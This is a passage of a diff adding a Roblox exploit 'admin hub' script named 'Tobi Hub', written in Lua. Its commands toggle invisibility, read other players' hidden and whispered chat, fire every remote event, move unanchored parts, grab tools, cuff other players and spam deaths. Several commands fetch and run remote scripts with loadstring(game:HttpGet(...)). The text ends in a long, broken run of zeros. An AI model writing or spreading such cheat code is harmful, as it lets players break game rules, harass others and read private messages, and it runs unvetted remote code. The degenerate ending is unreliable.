+		 function Respawn()
+			 IsRunning = false
+			 if IsInvis == true then
+				 pcall(function()
+					 Player.Character = Character
+					 wait()
+					 Character.Parent = workspace
+					 Character:FindFirstChildWhichIsA'Humanoid':Destroy()
+					 IsInvis = false
+					 InvisibleCharacter.Parent = nil
+					 invisRunning = false
+				 end)
+			 elseif IsInvis == false then
+				 pcall(function()
+					 Player.Character = Character
+					 wait()
+					 Character.Parent = workspace
+					 Character:FindFirstChildWhichIsA'Humanoid':Destroy()
+					 TurnVisible()
+				 end)
+			 end
+		 end
+	 
+		 local invisDied
+		 invisDied = InvisibleCharacter:FindFirstChildOfClass'Humanoid'.Died:Connect(function()
+			 Respawn()
+			 invisDied:Disconnect()
+			 end)
+			 
+		 function TurnVisible()
+			 if IsInvis == false then return end
+			 invisFix:Disconnect()
+			 invisDied:Disconnect()
+			 CF = workspace.CurrentCamera.CFrame
+			 Character = Character
+			 local CF_1 = Player.Character.HumanoidRootPart.CFrame
+			 Character.HumanoidRootPart.CFrame = CF_1
+			 InvisibleCharacter.Parent = game.Lighting
+			 Player.Character = Character
+			 Character.Parent = workspace
+			 IsInvis = false
+			 Player.Character.Animate.Disabled = true
+			 Player.Character.Animate.Disabled = false
+			 invisDied = Character:FindFirstChildOfClass'Humanoid'.Died:Connect(function()
+				 Respawn()
+				 invisDied:Disconnect()
+			 end)
+			 invisRunning = false
+			 end
+	 
+			 
+	 
+	 local CS = game:GetService("CollectionService")
+	 local UIS = game:GetService("UserInputService")
+	 
+	 UIS.InputBegan:Connect(function(input, gameProcessed)
+		 if input.UserInputType == Enum.UserInputType.Keyboard then
+			 if input.KeyCode == Enum.KeyCode.E and not gameProcessed then
+		   if IsInvis == false then
+			   IsInvis = true
+		 CF = game.Workspace.CurrentCamera.CFrame
+		 local CF_1 = game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame
+		 Character:MoveTo(Vector3.new(0,math.pi*1000000,0))
+		 game.Workspace.CurrentCamera.CameraType = Enum.CameraType.Scriptable
+		 wait(.1)
+		 game.Workspace.CurrentCamera.CameraType = Enum.CameraType.Custom
+		 InvisibleCharacter = InvisibleCharacter
+		 Character.Parent = game.Lighting
+		 InvisibleCharacter.Parent = game.Workspace
+		 InvisibleCharacter.HumanoidRootPart.CFrame = CF_1
+		 game.Players.LocalPlayer.Character = InvisibleCharacter
+		 local workspace = game.Workspace
+	 Players = game:GetService("Players")
+	 local speaker = game.Players.LocalPlayer
+	 workspace.CurrentCamera:remove()
+		 wait(.1)
+		 game.Workspace.CurrentCamera.CameraSubject = speaker.Character:FindFirstChildWhichIsA('Humanoid')
+		 game.Workspace.CurrentCamera.CameraType = "Custom"
+		 game.Players.LocalPlayer.CameraMinZoomDistance = 0.5
+		 game.Players.LocalPlayer.CameraMaxZoomDistance = 400
+		 game.Players.LocalPlayer.CameraMode = "Classic"
+		 game.Players.LocalPlayer.Character.Head.Anchored = false
+		 game.Players.LocalPlayer.Character.Animate.Disabled = true
+		 game.Players.LocalPlayer.Character.Animate.Disabled = false
+	 elseif IsInvis == true then
+	 TurnVisible()
+	 IsInvis = false
+	 end
+		end
+		end
+				 end)
+				 
+				 wait();
+ 
+ Notify({
+ Description = "Invisible loaded, press " .. Keybind .. " to toggle";
+ Title = "Tobi Hub";
+ Duration = 10;
+ 
+ });
+ 
+ if table.find({Enum.Platform.IOS, Enum.Platform.Android}, game:GetService("UserInputService"):GetPlatform()) then 
+	 wait();
+	 
+	 Notify({
+	 Description = "Tobi Hub has detected you using mobile you now have a invisible button click it to enable / disable invisibility";
+	 Title = "Tobi Hub";
+	 Duration = 7;
+	 });
+	 
+ 
+ local ScreenGui = Instance.new("ScreenGui")
+ local TextButton = Instance.new("TextButton")
+ local UICorner = Instance.new("UICorner")
+ local UIAspectRatioConstraint = Instance.new("UIAspectRatioConstraint")
+ 
+ --Properties:
+ 
+ ScreenGui.Parent = game.CoreGui
+ ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+ ScreenGui.ResetOnSpawn = false
+ 
+ TextButton.Parent = ScreenGui
+ TextButton.BackgroundColor3 = Color3.fromRGB(12, 4, 20)
+ TextButton.BackgroundTransparency = 0.140
+ TextButton.Position = UDim2.new(0.933, 0,0.621, 0)
+ TextButton.Size = UDim2.new(0.043, 0,0.083, 0)
+ TextButton.Font = Enum.Font.SourceSansBold
+ TextButton.Text = "Become Invisible"
+ TextButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+ TextButton.TextSize = 15.000
+ TextButton.TextWrapped = true
+ TextButton.Active = true
+ TextButton.Draggable = true
+ TextScaled = true
+ 
+ UICorner.Parent = TextButton
+ 
+ UIAspectRatioConstraint.Parent = TextButton
+ UIAspectRatioConstraint.AspectRatio = 1.060
+ 
+ -- Scripts:
+ 
+ local function FEPVI_fake_script() -- TextButton.LocalScript 
+	 local script = Instance.new('LocalScript', TextButton)
+ 
+	 IsInvis = false
+	 script.Parent.MouseButton1Click:Connect(function()
+   if IsInvis == false then
+			   IsInvis = true
+		 CF = game.Workspace.CurrentCamera.CFrame
+		 local CF_1 = game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame
+		 Character:MoveTo(Vector3.new(0,math.pi*1000000,0))
+		 game.Workspace.CurrentCamera.CameraType = Enum.CameraType.Scriptable
+		 wait(.1)
+		 game.Workspace.CurrentCamera.CameraType = Enum.CameraType.Custom
+		 InvisibleCharacter = InvisibleCharacter
+		 Character.Parent = game.Lighting
+		 InvisibleCharacter.Parent = game.Workspace
+		 InvisibleCharacter.HumanoidRootPart.CFrame = CF_1
+		 Player.Character = InvisibleCharacter
+		 local workspace = game.Workspace
+	 Players = game:GetService("Players")
+	 local speaker = game.Players.LocalPlayer
+	 workspace.CurrentCamera:remove()
+		 wait(.1)
+		 game.Workspace.CurrentCamera.CameraSubject = speaker.Character:FindFirstChildWhichIsA('Humanoid')
+		 game.Workspace.CurrentCamera.CameraType = "Custom"
+		 game.Players.LocalPlayer.CameraMinZoomDistance = 0.5
+		 game.Players.LocalPlayer.CameraMaxZoomDistance = 400
+		 game.Players.LocalPlayer.CameraMode = "Classic"
+		 game.Players.LocalPlayer.Character.Head.Anchored = false
+		 game.Players.LocalPlayer.Character.Animate.Disabled = true
+		 game.Players.LocalPlayer.Character.Animate.Disabled = false
+					 script.Parent.Text = "Become Visible"
+	 elseif IsInvis == true then
+	 TurnVisible()
+	 IsInvis = false
+				 script.Parent.Text = "Become Invisible"
+		 end
+	 end)
+ end
+ coroutine.wrap(FEPVI_fake_script)()
+ else
+ end
+ end)
+ 
+ cmd.add({"unchatspy"}, {"unchat", "Unspies on chat, enables chat, spies whispers etc."}, function()
+	 
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = "Chat spy enabled";
+ Title = "Tobi Hub";
+ Duration = 5;
+ 
+ });
+ --This script reveals ALL hidden messages in the default chat
+ --chat "/spy" to toggle!
+ enabled = false
+ --if true will check your messages too
+ spyOnMyself = true
+ --if true will chat the logs publicly (fun, risky)
+ public = false
+ --if true will use /me to stand out
+ publicItalics = true
+ --customize private logs
+ privateProperties = {
+	 Color = Color3.fromRGB(0,255,255); 
+	 Font = Enum.Font.SourceSansBold;
+	 TextSize = 18;
+ }
+ --////////////////////////////////////////////////////////////////
+ local StarterGui = game:GetService("StarterGui")
+ local Players = game:GetService("Players")
+ local player = Players.LocalPlayer
+ local saymsg = game:GetService("ReplicatedStorage"):WaitForChild("DefaultChatSystemChatEvents"):WaitForChild("SayMessageRequest")
+ local getmsg = game:GetService("ReplicatedStorage"):WaitForChild("DefaultChatSystemChatEvents"):WaitForChild("OnMessageDoneFiltering")
+ local instance = (_G.chatSpyInstance or 0) + 1
+ _G.chatSpyInstance = instance
+ 
+ local function onChatted(p,msg)
+	 if _G.chatSpyInstance == instance then
+		 if p==player and msg:lower():sub(1,4)=="/spy" then
+			 enabled = not enabled
+			 wait(0.3)
+			 print("XD")
+			 StarterGui:SetCore("ChatMakeSystemMessage",privateProperties)
+		 elseif enabled and (spyOnMyself==true or p~=player) then
+			 msg = msg:gsub("[\n\r]",''):gsub("\t",' '):gsub("[ ]+",' ')
+			 local hidden = true
+			 local conn = getmsg.OnClientEvent:Connect(function(packet,channel)
+				 if packet.SpeakerUserId==p.UserId and packet.Message==msg:sub(#msg-#packet.Message+1) and (channel=="All" or (channel=="Team" and public==false and Players[packet.FromSpeaker].Team==player.Team)) then
+					 hidden = false
+				 end
+			 end)
+			 wait(1)
+			 conn:Disconnect()
+			 if hidden and enabled then
+				 if public then
+					 saymsg:FireServer((publicItalics and "/me " or '').."{SPY} [".. p.Name .."]: "..msg,"All")
+				 else
+					 privateProperties.Text = "{SPY} [".. p.Name .."]: "..msg
+					 StarterGui:SetCore("ChatMakeSystemMessage",privateProperties)
+				 end
+			 end
+		 end
+	 end
+ end
+ 
+ for _,p in ipairs(Players:GetPlayers()) do
+	 p.Chatted:Connect(function(msg) onChatted(p,msg) end)
+ end
+ Players.PlayerAdded:Connect(function(p)
+	 p.Chatted:Connect(function(msg) onChatted(p,msg) end)
+ end)
+ print("XD")
+ StarterGui:SetCore("ChatMakeSystemMessage",privateProperties)
+ local chatFrame = player.PlayerGui.Chat.Frame
+ chatFrame.ChatChannelParentFrame.Visible = true
+ chatFrame.ChatBarParentFrame.Position = chatFrame.ChatChannelParentFrame.Position+UDim2.new(UDim.new(),chatFrame.ChatChannelParentFrame.Size.Y)
+ end)
+ 
+ cmd.add({"fireremotes"}, {"fireremotes", "Fires every remote."}, function()
+ local remoteamount = 0
+ 
+ for i,v in pairs(game:GetDescendants()) do
+		 if v:IsA("RemoteEvent") then
+  remoteamount = remoteamount + 1
+		 v:FireServer()
+		 if v:IsA("BindableEvent") then
+			  remoteamount = remoteamount + 1
+		 v:Fire()
+		 if v:IsA("RemoteFunction") then
+			  remoteamount = remoteamount + 1
+		 v:InvokeServer()
+		 end
+		 end
+		 end
+ end
+ wait();
+ 
+ Notify({
+ Description = "Fired " .. remoteamount .. " amount of remotes";
+ Title = "Tobi Hub";
+ Duration = 7;
+ 
+ });
+ end)
+ 
+ 
+ cmd.add({"uafollow", "unanchoredfollow"}, {"uafollow (unanchoredfollow)", "Makes unanchored parts follow you"}, function() 
+	 wait();
+	 
+	 Notify({
+	 Description = "Unanchored follow executed";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+ local LocalPlayer = game:GetService("Players").LocalPlayer
+ local unanchoredparts = {}
+ local movers = {}
+ for index, part in pairs(workspace:GetDescendants()) do
+	 if part:IsA("Part") and part.Anchored == false and part:IsDescendantOf(LocalPlayer.Character) == false then
+		 table.insert(unanchoredparts, part)
+		 part.Massless = true
+		 part.CanCollide = false
+		 if part:FindFirstChildOfClass("BodyPosition") ~= nil then
+			 part:FindFirstChildOfClass("BodyPosition"):Destroy()
+		 end
+	 end
+ end
+ for index, part in pairs(unanchoredparts) do
+	 local mover = Instance.new("BodyPosition", part)
+	 table.insert(movers, mover)
+	 mover.MaxForce = Vector3.new(math.huge, math.huge, math.huge)
+ end
+ repeat
+	 for index, mover in pairs(movers) do
+		 mover.Position = LocalPlayer.Character:FindFirstChild("HumanoidRootPart").CFrame:PointToWorldSpace(Vector3.new(0, 0, 5))
+	 end
+	 wait(0.5)
+ until LocalPlayer.Character:FindFirstChild("Humanoid").Health <= 0
+ for _, mover in pairs(movers) do
+	 mover:Destroy()
+ end
+ end)
+ 
+ cmd.add({"fov"}, {"fov <number>", "Makes your FOV to something custom you want (1-120 FOV)"}, function(...)
+ game.Workspace.CurrentCamera.FieldOfView = (...)
+ end)
+ 
+ cmd.add({"homebrew"}, {"homebrew", "Executes homebrew admin"}, function()
+	 _G.CustomUI = false
+ loadstring(game:HttpGet(('https://raw.githubusercontent.com/mgamingpro/HomebrewAdmin/master/Main'),true))()
+	 end)
+ 
+		 cmd.add({"iy", "i"}, {"iy {command} (i)", "Executes infinite yield scripts"}, function(...)
+			-- [[ thanks to homebrew devs for this ]] --
+			 if IYLOADED == false then
+				 local function copytable(tbl) local copy = {} for i,v in pairs(tbl) do copy[i] = v end return copy end
+				 local sandbox_env = copytable(getfenv())
+				 setmetatable(sandbox_env, {
+				 __index = function(self, i)
+					 if rawget(sandbox_env, i) then
+						 return rawget(sandbox_env, i)
+					 elseif getfenv()[i] then
+						 return getfenv()[i]
+					 end
+				 end
+				 })
+				 sandbox_env.game = nil
+				 iy, _ = game:HttpGet("https://raw.githubusercontent.com/EdgeIY/infiniteyield/master/source"):gsub("local Main", "Main"):gsub("Players.LocalPlayer.Chatted","Funny = Players.LocalPlayer.Chatted"):gsub("local lastMessage","notify = _G.notify\nlocal lastMessage")
+				 setfenv(loadstring(iy),sandbox_env)()
+				 iy_cmds_table = sandbox_env.CMDs
+				 iy_gui = sandbox_env.Main
+				 iy_chathandler = sandbox_env.Funny
+				 execCmd = sandbox_env.execCmd
+				 iy_gui:Destroy()
+				 pcall(function()
+					 iy_chathandler:Disconnect()
+				 end)
+				 IYLOADED = true
+			 end
+			 execCmd((...))
+			 end)
+ 
+	 cmd.add({"fatesadmin"}, {"fatesadmin", "Executes fates admin"}, function()
+		 loadstring(game:HttpGet("https://raw.githubusercontent.com/fatesc/fates-admin/main/main.lua"))();
+	 end)
+ 
+  cmd.add({"savetools", "stools"}, {"savetools (stools)", "puts your tools in players.localplayer"}, function()
+ for _,v in pairs(game.Players.LocalPlayer.Backpack:GetChildren()) do
+	 if (v:IsA("Tool")) then
+		 v.Parent = game.Players.LocalPlayer
+	 end
+ end
+ end)
+ 
+  cmd.add({"loadtools", "ltools"}, {"loadtools (ltools)", "puts your tools back in the backpack"}, function()
+ for _,v in pairs(game.Players.LocalPlayer:GetChildren()) do
+	 if (v:IsA("Tool")) then
+		 v.Parent = game.Players.LocalPlayer.Backpack
+	 end
+ end
+ end)
+  
+	 cmd.add({"grabtools", "gt"}, {"grabtools", "Grabs any dropped tools"}, function()
+		 local p = game:GetService("Players").LocalPlayer
+ local c = p.Character
+ if c and c:FindFirstChild("Humanoid") then
+	 for i,v in pairs(game:GetService("Workspace"):GetDescendants()) do
+		 if v:IsA("Tool") then
+			 c:FindFirstChild("Humanoid"):EquipTool(v)
+		 end
+	 end
+ end
+ wait();
+ 
+ Notify({
+ Description = "Grabbed all tools";
+ Title = "Tobi Hub";
+ Duration = 5;
+ 
+ });
+ end)
+ 
+ cmd.add({"ws", "speed", "walkspeed"}, {"walkspeed <number> (speed, ws)", "Makes your WalkSpeed whatever you want"}, function(...)
+	 game.Players.LocalPlayer.Character.Humanoid.WalkSpeed = (...)
+ end)
+ 
+		 cmd.add({"cuff", "jail"}, {"cuff <player> (jail)", "Cuffs the player"}, function(...)
+			 Username = (...)
+  
+ local target = getPlr(Username)
+ local THumanoidPart
+ local plrtorso
+ local TargetCharacter = target.Character
+	if TargetCharacter:FindFirstChild("Torso") then
+			plrtorso = TargetCharacter.Torso
+		elseif TargetCharacter:FindFirstChild("UpperTorso") then
+			plrtorso = TargetCharacter.UpperTorso
+		end
+		 local old = getChar().HumanoidRootPart.CFrame
+		 local tool = getBp():FindFirstChildOfClass("Tool") or getChar():FindFirstChildOfClass("Tool")
+		 if target == nil or tool == nil then return end
+		 local attWeld = attachTool(tool,CFrame.new(0,0,0))
+		 attachTool(tool,CFrame.new(0,0,0.2) * CFrame.Angles(math.rad(-90),0,0))
+		 tool.Grip = plrtorso.CFrame
+		 wait(0.07)
+ tool.Grip = CFrame.new(0, -7, -3)
+		 firetouchinterest(target.Character.Humanoid.RootPart,tool.Handle,0)
+		 firetouchinterest(target.Character.Humanoid.RootPart,tool.Handle,1)
+	 end)
+ 
+	 cmd.add({"jp", "jumppower"}, {"jumppower <number> (jp)", "Makes your JumpPower whatever you want"}, function(...)
+		 game.Players.LocalPlayer.Character.Humanoid.JumpPower = (...)
+		 end)
+ 
+		 cmd.add({"oofspam"}, {"oofspam", "Spams oof"}, function()
+			 _G.enabled = true
+ _G.speed = 100
+ local HRP = Humanoid.RootPart or Humanoid:FindFirstChild("HumanoidRootPart")
+ if not Humanoid or not _G.enabled then
+	if Humanoid and Humanoid.Health <= 0 then
+		Humanoid:Destroy()
+	end
+	return
+ end
+ Humanoid:SetStateEnabled(Enum.HumanoidStateType.Dead, false)
+ Humanoid.BreakJointsOnDeath = false
+ Humanoid.RequiresNeck = false
+ local con; con = RunService.Stepped:Connect(function()
+	if not Humanoid then return con:Disconnect() end
+	Humanoid:ChangeState(Enum.HumanoidStateType.Running)
+ end)
+ LocalPlayer.Character = nil
+ LocalPlayer.Character = Character
+ task.wait(Players.RespawnTime + 0.1)
+ while task.wait(1/_G.speed) do
+	Humanoid:ChangeState(Enum.HumanoidStateType.Dead)
+ end
+		 end)
+		 
+		 
+ 
+ cmd.add({"partgrabber"}, {"partgrabber", "Press Q"}, function()
+	 wait();
+	 
+	 Notify({
+	 Description = "Part grabber executed, press Q on a part";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+ local player = game.Players.LocalPlayer.Character
+ local mouse = game.Players.LocalPlayer:GetMouse()
+ local key = game:GetService("UserInputService")
+ 
+ BodyAngularVelocity = true
+ local keyyy = Enum.KeyCode.Q
+ 
+ 
+ local y = 5.7
+ local y2 = 7.2
+ local P = 1000000
+ local V = Vector3.new(100000,100000,100000)
+ local SBT = Instance.new("SelectionBox")
+ SBT.Name = "SB"
+ SBT.Parent = player.HumanoidRootPart
+ SBT.Adornee = player.HumanoidRootPart
+ SBT.Color3 = Color3.new(0,0,0)
+ 
+ while wait(.3) do
+ key.InputBegan:Connect(function(k)
+  if k.KeyCode == keyyy then
+  local handle = mouse.Target
+  if handle.Anchored == false then
+  wait(.3)
+  handle.Position = handle.Position + Vector3.new(0,1,0)
+  local BP = Instance.new("BodyPosition")
+  BP.Name = "BP"
+  BP.Parent = handle
+  BP.P = P
+  BP.MaxForce = V
+  local SB = Instance.new("SelectionBox")
+  SB.Name = "SB"
+  SB.Parent = handle
+  SB.Adornee = handle
+  local colour = math.random(1,7)
+	 if colour == 1 then
+  SB.Color3 = Color3.new(255,0,0)
+	 end
+	 if colour == 2 then
+  SB.Color3 = Color3.new(255,170,0)
+	 end
+	 if colour == 3 then
+  SB.Color3 = Color3.new(255,255,0)
+	 end
+	 if colour == 4 then
+  SB.Color3 = Color3.new(0,255,0)
+	 end
+	 if colour == 5 then
+  SB.Color3 = Color3.new(0,170,255)
+	 end
+	 if colour == 6 then
+  SB.Color3 = Color3.new(170,0,255)
+	 end
+	 if colour == 7 then
+  SB.Color3 = Color3.new(0,0,0)
+	 end
+  player.Torso.Anchored = true
+  if BodyAngularVelocity == true then
+   local BAV = Instance.new("BodyAngularVelocity")
+   BAV.Name = "BAV"
+   BAV.Parent = handle
+   BAV.P = 99900000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000